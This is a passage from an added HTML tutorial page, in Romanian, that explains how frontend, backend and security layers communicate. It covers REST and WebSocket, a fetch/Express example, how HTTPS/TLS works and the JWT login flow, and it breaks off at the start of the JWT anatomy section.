@@ -1,0 +1,756 @@
+<!DOCTYPE html>
+<html lang="ro">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Comunicare Frontend ↔ Backend — learn.dev</title>
+<link href="https://fonts.googleapis.com/css2?family=Syne:wght@400;700;800&family=DM+Mono:ital,wght@0,400;0,500;1,400&family=DM+Sans:wght@300;400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../css/base.css">
+<link rel="stylesheet" href="../css/navbar.css">
+<style>
+  :root {
+    --bg: #0a0a0f;
+    --surface: #13131a;
+    --surface2: #1c1c27;
+    --border: #2a2a3a;
+    --accent: #7c6aff;
+    --accent2: #ff6a8a;
+    --accent3: #6affd4;
+    --accent4: #ffd06a;
+    --text: #e8e8f0;
+    --muted: #6b6b85;
+    --code-bg: #0d0d14;
+  }
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    background: var(--bg); color: var(--text);
+    font-family: 'DM Sans', sans-serif; min-height: 100vh; overflow-x: hidden;
+  }
+</style>
+<style>
+  .page-content { padding: 96px 2rem 4rem; max-width: 1100px; margin: 0 auto; animation: fadeUp 0.4s ease; }
+  @keyframes fadeUp { from { opacity: 0; transform: translateY(12px); } to { opacity: 1; transform: translateY(0); } }
+
+  .section-header { margin-bottom: 3rem; }
+  .section-tag {
+    font-family: 'DM Mono', monospace; font-size: 0.75rem; color: var(--accent);
+    letter-spacing: 0.1em; text-transform: uppercase; margin-bottom: 0.75rem;
+  }
+  h1 {
+    font-family: 'Syne', sans-serif; font-size: clamp(2rem, 5vw, 3.5rem);
+    font-weight: 800; line-height: 1.05; letter-spacing: -0.03em; margin-bottom: 1rem;
+  }
+  h2 {
+    font-family: 'Syne', sans-serif; font-size: 1.6rem; font-weight: 800;
+    letter-spacing: -0.02em; margin: 3rem 0 1.5rem; color: var(--text);
+  }
+  h3.sub-section {
+    font-family: 'Syne', sans-serif; font-size: 1.2rem; font-weight: 700;
+    letter-spacing: -0.01em; margin: 2.5rem 0 1rem; color: var(--text);
+  }
+  .section-intro { color: var(--muted); font-size: 1.05rem; line-height: 1.7; max-width: 650px; }
+
+  .analogy {
+    background: var(--surface); border: 1px solid var(--border); border-radius: 16px;
+    padding: 1.5rem 2rem; margin-bottom: 2rem; position: relative; overflow: hidden;
+  }
+  .analogy::before { content: '💡'; font-size: 1.5rem; position: absolute; top: 1.5rem; right: 1.5rem; opacity: 0.6; }
+  .analogy strong {
+    display: block; font-family: 'Syne', sans-serif; font-size: 0.8rem; font-weight: 700;
+    letter-spacing: 0.08em; text-transform: uppercase; color: var(--accent4); margin-bottom: 0.5rem;
+  }
+  .analogy p { color: var(--text); line-height: 1.6; margin-bottom: 0.4rem; }
+
+  .explanation-block {
+    background: var(--surface); border: 1px solid var(--border); border-radius: 16px;
+    padding: 1.8rem 2rem; margin-bottom: 2rem;
+  }
+  .explanation-block p {
+    color: var(--text); line-height: 1.7; font-size: 0.92rem; margin-bottom: 0.8rem;
+  }
+  .explanation-block p:last-child { margin-bottom: 0; }
+  .explanation-block .highlight {
+    color: var(--accent3); font-weight: 500;
+  }
+  .explanation-block .warn {
+    color: var(--accent2); font-weight: 500;
+  }
+
+  .step-list {
+    list-style: none; padding: 0; margin: 1rem 0;
+  }
+  .step-list li {
+    display: flex; gap: 0.8rem; align-items: flex-start; margin-bottom: 1rem;
+    font-size: 0.9rem; line-height: 1.6; color: var(--text);
+  }
+  .step-num {
+    flex-shrink: 0; width: 28px; height: 28px; border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    font-family: 'DM Mono', monospace; font-size: 0.75rem; font-weight: 700;
+  }
+
+  .diagram {
+    background: var(--surface); border: 1px solid var(--border); border-radius: 16px;
+    padding: 2rem; margin-bottom: 2rem;
+  }
+  .diagram h3 {
+    font-family: 'Syne', sans-serif; font-size: 1rem; font-weight: 700;
+    margin-bottom: 1.5rem; color: var(--muted); letter-spacing: 0.04em; text-transform: uppercase;
+  }
+
+  .comm-flow {
+    display: flex; align-items: center; gap: 0; flex-wrap: nowrap;
+    overflow-x: auto; padding: 1rem 0;
+  }
+  .comm-node {
+    flex-shrink: 0; text-align: center; padding: 1rem 1.2rem;
+    background: var(--surface2); border: 1px solid var(--border);
+    border-radius: 12px; min-width: 110px;
+  }
+  .comm-node .icon { font-size: 2rem; margin-bottom: 0.4rem; }
+  .comm-node .label {
+    font-family: 'DM Mono', monospace; font-size: 0.72rem;
+    text-transform: uppercase; letter-spacing: 0.06em;
+  }
+  .comm-node .sublabel { font-size: 0.75rem; color: var(--muted); margin-top: 0.2rem; }
+  .comm-arrow {
+    flex-shrink: 0; display: flex; flex-direction: column;
+    align-items: center; padding: 0 0.4rem; gap: 0.2rem;
+  }
+  .comm-arrow .arrow-label {
+    font-family: 'DM Mono', monospace; font-size: 0.65rem;
+    padding: 2px 8px; border-radius: 20px; white-space: nowrap;
+  }
+</style>
+<style>
+  .chat-msg {
+    display: flex; gap: 0.8rem; align-items: flex-start; margin-bottom: 1rem;
+  }
+  .chat-avatar {
+    flex-shrink: 0; width: 36px; height: 36px; border-radius: 50%;
+    display: flex; align-items: center; justify-content: center; font-size: 1rem;
+  }
+  .chat-role {
+    font-family: 'DM Mono', monospace; font-size: 0.7rem; margin-bottom: 0.3rem;
+    letter-spacing: 0.04em;
+  }
+  .chat-bubble {
+    border-radius: 0 12px 12px 12px; padding: 0.8rem 1rem;
+    font-size: 0.85rem; color: var(--text); line-height: 1.5;
+  }
+
+  .concept-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 1rem; margin-bottom: 2rem; }
+  .concept-card {
+    background: var(--surface); border: 1px solid var(--border); border-radius: 14px;
+    padding: 1.4rem; transition: border-color 0.2s, transform 0.2s;
+  }
+  .concept-card:hover { border-color: var(--accent); transform: translateY(-2px); }
+  .concept-card .concept-icon { font-size: 2rem; margin-bottom: 0.8rem; }
+  .concept-card .concept-title {
+    font-family: 'DM Mono', monospace; font-size: 0.8rem; font-weight: 600;
+    color: var(--accent); text-transform: uppercase; letter-spacing: 0.06em; margin-bottom: 0.5rem;
+  }
+  .concept-card .concept-desc { font-size: 0.88rem; color: var(--text); line-height: 1.55; }
+
+  ::-webkit-scrollbar { width: 6px; height: 6px; }
+  ::-webkit-scrollbar-track { background: var(--surface); }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+  @media (max-width: 600px) { .concept-grid { grid-template-columns: 1fr; } h1 { font-size: 2rem; } }
+</style>
+</head>
+<body>
+
+<nav class="navbar" role="navigation" aria-label="Main navigation">
+  <a href="../index.html" class="nav-logo"><span class="logo-dot" aria-hidden="true"></span> learn.dev</a>
+  <button class="nav-toggle" aria-label="Toggle menu"><span></span><span></span><span></span></button>
+  <ul class="nav-menu">
+    <li class="nav-item"><a href="../index.html" class="nav-link">Acasă</a></li>
+    <li class="nav-item">
+      <a href="frontend.html" class="nav-link">Frontend <span class="nav-caret" aria-hidden="true">▾</span></a>
+      <div class="nav-dropdown" role="menu">
+        <a href="frontend.html#internet" class="dd-item" role="menuitem"><span class="dd-icon">🌐</span><span class="dd-label">Internet</span></a>
+        <a href="frontend.html#http" class="dd-item" role="menuitem"><span class="dd-icon">📡</span><span class="dd-label">HTTP</span></a>
+        <a href="frontend.html#oop" class="dd-item" role="menuitem"><span class="dd-icon">🧱</span><span class="dd-label">OOP & Clase</span></a>
+        <a href="frontend.html#promises" class="dd-item" role="menuitem"><span class="dd-icon">⏳</span><span class="dd-label">Promises</span></a>
+        <a href="frontend.html#async" class="dd-item" role="menuitem"><span class="dd-icon">⚡</span><span class="dd-label">Async / Await</span></a>
+        <a href="frontend.html#fetch" class="dd-item" role="menuitem"><span class="dd-icon">🔗</span><span class="dd-label">Fetch API</span></a>
+      </div>
+    </li>
+    <li class="nav-item">
+      <a href="git.html" class="nav-link">Git <span class="nav-caret" aria-hidden="true">▾</span></a>
+      <div class="nav-dropdown" role="menu">
+        <a href="frontend.html#git" class="dd-item" role="menuitem"><span class="dd-icon">🌿</span><span class="dd-label">Git Intro</span></a>
+        <a href="git.html" class="dd-item" role="menuitem"><span class="dd-icon">🌳</span><span class="dd-label">Git Branching</span></a>
+      </div>
+    </li>
+    <li class="nav-item"><a href="communication.html" class="nav-link active">Comunicare</a></li>
+  </ul>
+  <div class="nav-actions"><span class="nav-badge">v2.0</span></div>
+</nav>
+
+<div class="page-content">
+  <div class="section-header">
+    <div class="section-tag">Comunicare — Frontend ↔ Backend ↔ Securitate</div>
+    <h1>Cum comunică<br>componentele unei aplicații</h1>
+    <p class="section-intro">Frontend-ul, backend-ul și stratul de securitate nu sunt izolate — ele vorbesc constant între ele. Înțelege cum comunică și vei ști cum să construiești aplicații care funcționează de la cap la coadă.</p>
+  </div>
+
+  <!-- ═══════ ANALOGIE GENERALĂ ═══════ -->
+  <div class="analogy">
+    <strong>Gândește-te la un restaurant</strong>
+    <p>Frontend-ul e sala restaurantului — ce vede clientul. Backend-ul e bucătăria — unde se pregătește totul. API-ul e chelnerul — duce comenzi și aduce mâncare. Securitatea e bodyguard-ul de la intrare — verifică cine are voie să intre și ce poate comanda.</p>
+  </div>
+
+  <!-- ═══════ DIAGRAMA COMPLETĂ DE COMUNICARE ═══════ -->
+  <div class="diagram">
+    <h3>🔄 Fluxul complet: de la click la răspuns</h3>
+    <div class="comm-flow">
+      <div class="comm-node" style="border-color:rgba(124,106,255,0.3);">
+        <div class="icon">👆</div>
+        <div class="label" style="color:var(--accent);">User Click</div>
+        <div class="sublabel">Apasă "Login"</div>
+      </div>
+      <div class="comm-arrow">
+        <div class="arrow-label" style="background:rgba(124,106,255,0.15);color:var(--accent);">event</div>
+        <svg width="32" height="16" viewBox="0 0 32 16"><path d="M0 8 L28 8 M22 2 L28 8 L22 14" stroke="#7c6aff" stroke-width="2" fill="none"/></svg>
+      </div>
+      <div class="comm-node" style="border-color:rgba(124,106,255,0.3);">
+        <div class="icon">🖥️</div>
+        <div class="label" style="color:var(--accent);">Frontend</div>
+        <div class="sublabel">fetch("/api/login")</div>
+      </div>
+      <div class="comm-arrow">
+        <div class="arrow-label" style="background:rgba(255,208,106,0.15);color:var(--accent4);">HTTPS POST</div>
+        <svg width="32" height="16" viewBox="0 0 32 16"><path d="M0 8 L28 8 M22 2 L28 8 L22 14" stroke="#ffd06a" stroke-width="2" fill="none"/></svg>
+      </div>
+      <div class="comm-node" style="border-color:rgba(255,106,138,0.3);background:rgba(255,106,138,0.04);">
+        <div class="icon">🛡️</div>
+        <div class="label" style="color:var(--accent2);">Securitate</div>
+        <div class="sublabel">CORS, HTTPS, JWT</div>
+      </div>
+      <div class="comm-arrow">
+        <div class="arrow-label" style="background:rgba(106,255,212,0.15);color:var(--accent3);">Autorizat ✓</div>
+        <svg width="32" height="16" viewBox="0 0 32 16"><path d="M0 8 L28 8 M22 2 L28 8 L22 14" stroke="#6affd4" stroke-width="2" fill="none"/></svg>
+      </div>
+      <div class="comm-node" style="border-color:rgba(106,255,212,0.3);">
+        <div class="icon">🔧</div>
+        <div class="label" style="color:var(--accent3);">Backend</div>
+        <div class="sublabel">Procesează cererea</div>
+      </div>
+      <div class="comm-arrow">
+        <div class="arrow-label" style="background:rgba(106,255,212,0.15);color:var(--accent3);">Query</div>
+        <svg width="32" height="16" viewBox="0 0 32 16"><path d="M0 8 L28 8 M22 2 L28 8 L22 14" stroke="#6affd4" stroke-width="2" fill="none"/></svg>
+      </div>
+      <div class="comm-node" style="border-color:rgba(255,106,138,0.3);">
+        <div class="icon">🗄️</div>
+        <div class="label" style="color:var(--accent2);">Database</div>
+        <div class="sublabel">Verifică user</div>
+      </div>
+    </div>
+    <div style="text-align:center;padding:0.5rem 0;">
+      <svg width="100%" height="30" viewBox="0 0 700 30"><path d="M600 5 L100 5 M106 0 L100 5 L106 10" stroke="#6affd4" stroke-width="1.5" fill="none" stroke-dasharray="4,3"/><text x="350" y="25" text-anchor="middle" font-family="DM Mono,monospace" font-size="11" fill="#6b6b85">← JSON Response: { token, user } ←</text></svg>
+    </div>
+  </div>
+
+  <!-- ═══════ SECȚIUNEA 1: FRONTEND ↔ BACKEND ═══════ -->
+  <h2>🖥️ ↔ 🔧 Frontend & Backend</h2>
+
+  <div class="analogy">
+    <strong>Contractul API</strong>
+    <p>Frontend-ul și backend-ul comunică printr-un "contract" — API-ul. Frontend-ul știe exact ce URL-uri poate apela, ce date trimite, și ce primește înapoi. Dacă una din părți schimbă contractul fără să anunțe, totul se strică. De aceea documentația API (Swagger/OpenAPI) e critică.</p>
+  </div>
+
+  <div class="diagram">
+    <h3>📡 REST API — Cum vorbesc Frontend și Backend</h3>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;margin-bottom:1rem;">
+      <div style="background:rgba(124,106,255,0.06);border:1px solid rgba(124,106,255,0.2);border-radius:12px;padding:1.2rem;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:0.8rem;">🖥️ Frontend trimite</div>
+        <div style="background:var(--code-bg);border:1px solid var(--border);border-radius:8px;padding:0.8rem;font-family:'DM Mono',monospace;font-size:0.78rem;line-height:1.7;white-space:pre;overflow-x:auto;"><span style="color:#c792ea;">const</span> res = <span style="color:#c792ea;">await</span> <span style="color:#82aaff;">fetch</span>(<span style="color:#c3e88d;">"/api/users"</span>, {
+  <span style="color:var(--accent3);">method</span>: <span style="color:#c3e88d;">"POST"</span>,
+  <span style="color:var(--accent3);">headers</span>: {
+    <span style="color:#c3e88d;">"Content-Type"</span>: <span style="color:#c3e88d;">"application/json"</span>,
+    <span style="color:#c3e88d;">"Authorization"</span>: <span style="color:#c3e88d;">"Bearer token123"</span>
+  },
+  <span style="color:var(--accent3);">body</span>: JSON.<span style="color:#82aaff;">stringify</span>({
+    <span style="color:var(--accent3);">name</span>: <span style="color:#c3e88d;">"Maria"</span>,
+    <span style="color:var(--accent3);">email</span>: <span style="color:#c3e88d;">"[email]"</span>
+  })
+});</div>
+      </div>
+      <div style="background:rgba(106,255,212,0.06);border:1px solid rgba(106,255,212,0.2);border-radius:12px;padding:1.2rem;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent3);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:0.8rem;">🔧 Backend primește & răspunde</div>
+        <div style="background:var(--code-bg);border:1px solid var(--border);border-radius:8px;padding:0.8rem;font-family:'DM Mono',monospace;font-size:0.78rem;line-height:1.7;white-space:pre;overflow-x:auto;"><span style="color:#546e7a;">// Express.js (Node)</span>
+app.<span style="color:#82aaff;">post</span>(<span style="color:#c3e88d;">"/api/users"</span>, (req, res) => {
+  <span style="color:#c792ea;">const</span> { name, email } = req.body;
+
+  <span style="color:#546e7a;">// Salvează în DB</span>
+  <span style="color:#c792ea;">const</span> user = db.<span style="color:#82aaff;">create</span>({ name, email });
+
+  res.<span style="color:#82aaff;">status</span>(<span style="color:#f78c6c;">201</span>).<span style="color:#82aaff;">json</span>({
+    <span style="color:var(--accent3);">id</span>: user.id,
+    <span style="color:var(--accent3);">name</span>: user.name
+  });
+});</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ═══════ TIPURI DE COMUNICARE ═══════ -->
+  <div class="concept-grid">
+    <div class="concept-card">
+      <div class="concept-icon">📡</div>
+      <div class="concept-title">REST API</div>
+      <div class="concept-desc">Cel mai comun. Fiecare resursă are un URL: <code style="color:var(--accent3)">/api/users</code>, <code style="color:var(--accent3)">/api/posts</code>. Folosești metode HTTP (GET, POST, PUT, DELETE) pentru operații.</div>
+    </div>
+    <div class="concept-card">
+      <div class="concept-icon">🔮</div>
+      <div class="concept-title">GraphQL</div>
+      <div class="concept-desc">Un singur endpoint. Frontend-ul cere exact ce câmpuri vrea — nu mai mult, nu mai puțin. Ideal când ai nevoie de date complexe din mai multe surse.</div>
+    </div>
+    <div class="concept-card">
+      <div class="concept-icon">⚡</div>
+      <div class="concept-title">WebSocket</div>
+      <div class="concept-desc">Conexiune permanentă, bidirecțională. Serverul poate trimite date fără ca frontend-ul să ceară. Perfect pentru chat, notificări live, jocuri.</div>
+    </div>
+    <div class="concept-card">
+      <div class="concept-icon">📨</div>
+      <div class="concept-title">Server-Sent Events</div>
+      <div class="concept-desc">Serverul trimite actualizări în timp real, dar doar într-o direcție (server → client). Mai simplu decât WebSocket. Bun pentru feed-uri live.</div>
+    </div>
+  </div>
+
+  <!-- REST vs WebSocket visual comparison -->
+  <div class="diagram">
+    <h3>📡 REST vs ⚡ WebSocket — Când folosești ce?</h3>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;">
+      <div style="padding:1.2rem;background:rgba(124,106,255,0.06);border:1px solid rgba(124,106,255,0.2);border-radius:12px;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.82rem;color:var(--accent);font-weight:600;margin-bottom:0.6rem;">📡 REST (Request → Response)</div>
+        <div style="font-size:0.82rem;color:var(--muted);line-height:1.5;margin-bottom:0.8rem;">Clientul cere, serverul răspunde. Conexiunea se închide. Ca un SMS — trimiți, primești răspuns, gata.</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--muted);line-height:1.6;">
+          ✅ CRUD simplu (users, posts)<br>
+          ✅ Formulare, pagini statice<br>
+          ✅ Când nu ai nevoie de real-time
+        </div>
+      </div>
+      <div style="padding:1.2rem;background:rgba(106,255,212,0.06);border:1px solid rgba(106,255,212,0.2);border-radius:12px;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.82rem;color:var(--accent3);font-weight:600;margin-bottom:0.6rem;">⚡ WebSocket (Conexiune permanentă)</div>
+        <div style="font-size:0.82rem;color:var(--muted);line-height:1.5;margin-bottom:0.8rem;">Conexiunea rămâne deschisă. Ambele părți pot trimite oricând. Ca un apel telefonic — vorbești liber.</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--muted);line-height:1.6;">
+          ✅ Chat în timp real<br>
+          ✅ Notificări live, jocuri<br>
+          ✅ Dashboard-uri cu date live
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ═══════════════════════════════════════════════════════ -->
+  <!-- ═══════ SECȚIUNEA 2: SECURITATE (EXTINSĂ) ═══════════ -->
+  <!-- ═══════════════════════════════════════════════════════ -->
+  <h2>🛡️ Securitate — Cine are voie și cum</h2>
+
+  <div class="explanation-block">
+    <p>Când construiești o aplicație web, securitatea nu e un bonus — e fundația. Fiecare cerere care pleacă din browser-ul utilizatorului spre server trece prin mai multe "straturi de protecție". Dacă unul lipsește, aplicația ta e vulnerabilă. Hai să le luăm pe rând, ca o poveste: de la momentul în care user-ul apasă un buton, până când datele ajung în siguranță la server și înapoi.</p>
+    <p>Imaginează-ți că trimiți o scrisoare importantă (cu parola ta, de exemplu). Fără securitate, oricine de pe drum poate citi scrisoarea, poate schimba conținutul, sau poate pretinde că e altcineva. <span class="highlight">HTTPS</span> sigilează plicul. <span class="highlight">JWT</span> dovedește cine ești. <span class="highlight">CORS</span> decide cine are voie să trimită scrisori. Iar protecția contra <span class="warn">XSS</span> și <span class="warn">CSRF</span> te apără de cei care vor să trimită scrisori în numele tău.</p>
+  </div>
+
+  <div class="analogy">
+    <strong>Gândește-te la un aeroport</strong>
+    <p><strong style="color:var(--accent3)">Autentificarea</strong> e pașaportul — dovedești cine ești.</p>
+    <p><strong style="color:var(--accent4)">Autorizarea</strong> e boarding pass-ul — dovedești că ai voie pe zborul ăla.</p>
+    <p><strong style="color:var(--accent2)">HTTPS</strong> e tunelul securizat prin care treci — nimeni nu poate vedea ce ai în bagaje.</p>
+    <p><strong style="color:var(--accent)">CORS</strong> e lista de țări acceptate — doar anumite origini pot accesa serverul.</p>
+  </div>
+
+  <!-- ═══════ HTTPS / TLS — DETALIAT ═══════ -->
+  <h3 class="sub-section">🔒 HTTPS / TLS — Tunelul securizat</h3>
+
+  <div class="explanation-block">
+    <p>Când tastezi o parolă într-un formular de login și apeși "Trimite", datele alea călătoresc prin internet — prin routere, servere intermediare, rețele WiFi publice. <span class="warn">Fără HTTPS, oricine aflat pe aceeași rețea (un hacker la cafenea, de exemplu) poate intercepta și citi tot ce trimiți</span> — parole, date personale, numere de card. Asta se numește un atac "man-in-the-middle".</p>
+    <p><span class="highlight">HTTPS (HTTP Secure)</span> rezolvă asta prin criptare. Folosește un protocol numit <span class="highlight">TLS (Transport Layer Security)</span> care creează un "tunel" criptat între browser-ul tău și server. Chiar dacă cineva interceptează datele, vede doar caractere aleatorii — nu poate descifra nimic.</p>
+  </div>
+
+  <div class="diagram">
+    <h3>🔒 Cum funcționează HTTPS — Pas cu pas</h3>
+    <ol class="step-list">
+      <li>
+        <span class="step-num" style="background:rgba(124,106,255,0.2);color:var(--accent);">1</span>
+        <div><strong style="color:var(--accent);">Browser-ul cere conexiune securizată</strong> — Când accesezi <code style="font-family:'DM Mono',monospace;color:var(--accent3);">https://site.com</code>, browser-ul spune: "Vreau o conexiune criptată". Asta se numește "Client Hello".</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(106,255,212,0.2);color:var(--accent3);">2</span>
+        <div><strong style="color:var(--accent3);">Serverul trimite certificatul SSL</strong> — Serverul răspunde cu un certificat digital (emis de o autoritate de încredere, cum ar fi Let's Encrypt). Certificatul conține cheia publică a serverului și dovedește că serverul e cine pretinde că e.</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,208,106,0.2);color:var(--accent4);">3</span>
+        <div><strong style="color:var(--accent4);">Browser-ul verifică certificatul</strong> — Browser-ul verifică: "E certificatul valid? E emis de o autoritate de încredere? Nu a expirat?" Dacă ceva e în neregulă, vezi acel avertisment roșu "Conexiunea nu este securizată".</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,106,138,0.2);color:var(--accent2);">4</span>
+        <div><strong style="color:var(--accent2);">Se stabilește cheia de sesiune</strong> — Browser-ul și serverul negociază o cheie secretă de sesiune (prin schimb de chei Diffie-Hellman). De acum, tot traficul e criptat cu această cheie. Nimeni din exterior nu o cunoaște.</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(124,106,255,0.2);color:var(--accent);">5</span>
+        <div><strong style="color:var(--accent);">Comunicare criptată</strong> — Toate datele (parole, formulare, JSON-uri) sunt criptate înainte de a fi trimise. Chiar dacă cineva interceptează pachetele, vede doar text aleatoriu, imposibil de descifrat.</div>
+      </li>
+    </ol>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;margin-top:1.5rem;">
+      <div style="background:rgba(255,106,138,0.06);border:1px solid rgba(255,106,138,0.2);border-radius:12px;padding:1.2rem;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent2);margin-bottom:0.6rem;">❌ FĂRĂ HTTPS (HTTP)</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.78rem;color:var(--muted);line-height:1.6;margin-bottom:0.5rem;">
+          User → <span style="color:var(--accent2);">password: "parola123"</span> → Server<br>
+          <span style="color:var(--accent2);">🕵️ Hacker vede: "parola123"</span>
+        </div>
+        <div style="font-size:0.78rem;color:var(--muted);line-height:1.5;">Datele circulă în text clar. Oricine pe rețea le poate citi.</div>
+      </div>
+      <div style="background:rgba(106,255,212,0.06);border:1px solid rgba(106,255,212,0.2);border-radius:12px;padding:1.2rem;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent3);margin-bottom:0.6rem;">✅ CU HTTPS (TLS)</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.78rem;color:var(--muted);line-height:1.6;margin-bottom:0.5rem;">
+          User → <span style="color:var(--accent3);">🔐 a7f3k9x2m...</span> → Server<br>
+          <span style="color:var(--accent3);">🕵️ Hacker vede: "a7f3k9x2m..."</span>
+        </div>
+        <div style="font-size:0.78rem;color:var(--muted);line-height:1.5;">Datele sunt criptate. Hackerul vede doar caractere aleatorii.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ═══════ JWT — DETALIAT ═══════ -->
+  <h3 class="sub-section">🎫 JWT (JSON Web Token) — Pașaportul digital</h3>
+
+  <div class="explanation-block">
+    <p>Hai să ne gândim la o problemă practică: user-ul s-a logat cu succes. Serverul știe că e "Maria, admin". Dar HTTP e <span class="highlight">stateless</span> — fiecare cerere e independentă. Serverul nu "își amintește" cine ești de la o cerere la alta. Deci cum știe serverul, la următoarea cerere, că ești tot Maria?</p>
+    <p>Soluția veche era <span class="warn">sesiuni pe server</span> — serverul salva într-o bază de date "sesiunea 123 = Maria, admin" și trimitea un cookie cu ID-ul sesiunii. Problema? Dacă ai 10 servere (load balancing), toate trebuie să aibă acces la aceeași bază de date de sesiuni. E complicat și lent.</p>
+    <p><span class="highlight">JWT rezolvă asta elegant</span>: în loc să stocheze informația pe server, serverul creează un "pașaport digital" — un token semnat criptografic — care conține toate informațiile necesare (cine ești, ce rol ai, când expiră). Frontend-ul primește acest token și îl trimite cu fiecare cerere. Serverul doar verifică semnătura — nu trebuie să acceseze nicio bază de date.</p>
+  </div>
+
+  <div class="diagram">
+    <h3>🔐 Povestea completă: de la login la acces protejat</h3>
+    <ol class="step-list">
+      <li>
+        <span class="step-num" style="background:rgba(124,106,255,0.2);color:var(--accent);">1</span>
+        <div><strong style="color:var(--accent);">User-ul trimite credențialele</strong> — Maria completează formularul de login cu email și parolă. Frontend-ul face un <code style="font-family:'DM Mono',monospace;color:var(--accent3);">POST /api/login</code> cu aceste date (prin HTTPS, desigur).</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(106,255,212,0.2);color:var(--accent3);">2</span>
+        <div><strong style="color:var(--accent3);">Serverul verifică în baza de date</strong> — Backend-ul caută email-ul în DB, compară parola (hash-uită cu bcrypt) cu cea stocată. Dacă se potrivesc, user-ul e autentificat.</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,208,106,0.2);color:var(--accent4);">3</span>
+        <div><strong style="color:var(--accent4);">Serverul creează JWT-ul</strong> — Serverul ia datele user-ului (id: 42, role: "admin"), le pune în payload, adaugă o dată de expirare (ex: 15 minute), și semnează totul cu o <span class="highlight">cheie secretă</span> pe care doar serverul o cunoaște. Rezultatul e un string lung: <code style="font-family:'DM Mono',monospace;font-size:0.8rem;color:var(--muted);">eyJhbG...payload...semnatura</code></div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,106,138,0.2);color:var(--accent2);">4</span>
+        <div><strong style="color:var(--accent2);">Frontend-ul stochează token-ul</strong> — Browser-ul primește JWT-ul și îl salvează (în localStorage sau, mai sigur, într-un HttpOnly cookie). De acum, la fiecare cerere, frontend-ul atașează token-ul în header: <code style="font-family:'DM Mono',monospace;color:var(--accent4);">Authorization: Bearer eyJhbG...</code></div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(124,106,255,0.2);color:var(--accent);">5</span>
+        <div><strong style="color:var(--accent);">Serverul verifică token-ul la fiecare cerere</strong> — Când Maria cere <code style="font-family:'DM Mono',monospace;color:var(--accent3);">GET /api/profile</code>, serverul ia token-ul din header, verifică semnătura cu cheia secretă, verifică dacă nu a expirat, și extrage datele: "Aha, e Maria, admin, acces permis". Totul fără a accesa baza de date.</div>
+      </li>
+    </ol>
+  </div>
+
+  <div class="diagram">
+    <h3>🔐 Fluxul de autentificare (JWT) — Vizual</h3>
+    <div class="comm-flow">
+      <div class="comm-node" style="border-color:rgba(124,106,255,0.3);">
+        <div class="icon">👤</div>
+        <div class="label" style="color:var(--accent);">User</div>
+        <div class="sublabel">email + parolă</div>
+      </div>
+      <div class="comm-arrow">
+        <div class="arrow-label" style="background:rgba(255,208,106,0.15);color:var(--accent4);">POST /login</div>
+        <svg width="32" height="16" viewBox="0 0 32 16"><path d="M0 8 L28 8 M22 2 L28 8 L22 14" stroke="#ffd06a" stroke-width="2" fill="none"/></svg>
+      </div>
+      <div class="comm-node" style="border-color:rgba(106,255,212,0.3);">
+        <div class="icon">🔧</div>
+        <div class="label" style="color:var(--accent3);">Server</div>
+        <div class="sublabel">Verifică credențiale</div>
+      </div>
+      <div class="comm-arrow">
+        <div class="arrow-label" style="background:rgba(106,255,212,0.15);color:var(--accent3);">JWT Token</div>
+        <svg width="32" height="16" viewBox="0 0 32 16"><path d="M32 8 L4 8 M10 2 L4 8 L10 14" stroke="#6affd4" stroke-width="2" fill="none"/></svg>
+      </div>
+      <div class="comm-node" style="border-color:rgba(124,106,255,0.3);">
+        <div class="icon">🖥️</div>
+        <div class="label" style="color:var(--accent);">Frontend</div>
+        <div class="sublabel">Stochează token</div>
+      </div>
+      <div class="comm-arrow">
+        <div class="arrow-label" style="background:rgba(124,106,255,0.15);color:var(--accent);">Bearer token</div>
+        <svg width="32" height="16" viewBox="0 0 32 16"><path d="M0 8 L28 8 M22 2 L28 8 L22 14" stroke="#7c6aff" stroke-width="2" fill="none"/></svg>
+      </div>
+      <div class="comm-node" style="border-color:rgba(106,255,212,0.3);">
+        <div class="icon">🔓</div>
+        <div class="label" style="color:var(--accent3);">API Protejat</div>
+        <div class="sublabel">Acces permis ✓</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- JWT ANATOMY -->
+  <div class="diagram">
+    <h3>🎫 Anatomia unui JWT Token</h3>
+    <div class="explanation-block" style="background:transparent;border:none;padding:0 0 1rem 0;">
+      <p>Un JWT e format din 3 părți, separate prin puncte. Fiecare parte e codificată în Base64 (nu criptată — oricine o poate decoda). Secretul stă în <span class="highlight">semnătură</span>: dacă cineva modifică payload-ul, semnătura nu se mai potrivește și serverul respinge token-ul.</p>
+    </div>
+    <div style="display:flex;gap:0;border-radius:12px;overflow:hidden;margin-bottom:1rem;flex-wrap:wrap;">
